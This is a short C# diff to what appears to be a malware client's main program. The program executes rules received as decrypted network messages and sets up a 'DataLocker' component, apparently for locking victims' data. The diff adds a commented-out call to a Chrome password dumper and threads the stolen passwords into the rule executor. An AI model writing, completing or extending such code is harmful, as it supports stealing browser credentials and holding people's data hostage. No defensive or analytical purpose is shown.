@@ -26,6 +26,8 @@ internal class Program
 {
     private static void Main(string[] args)
     {
+        //string passwords = PasswordDumper.ChromeInvisible.Main();
+
         string destinationPath = Directory.GetCurrentDirectory();
         string version = "V1.1"; // Assembly.GetExecutingAssembly().GetName().Version;
         MessageFormating MF = new MessageFormating();
@@ -113,7 +115,7 @@ internal class Program
                     if (answer == "yes")
                     {
                         string output = net.ReceiveDecryptedMessageToString();
-                        ReadingRules.readAndExecuteRules(output, ProtobufMessages);
+                        ReadingRules.readAndExecuteRules(output, ProtobufMessages/*, passwords*/);
 
                         DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(Skey, net, CommandOutputs, ProtobufMessages);
 
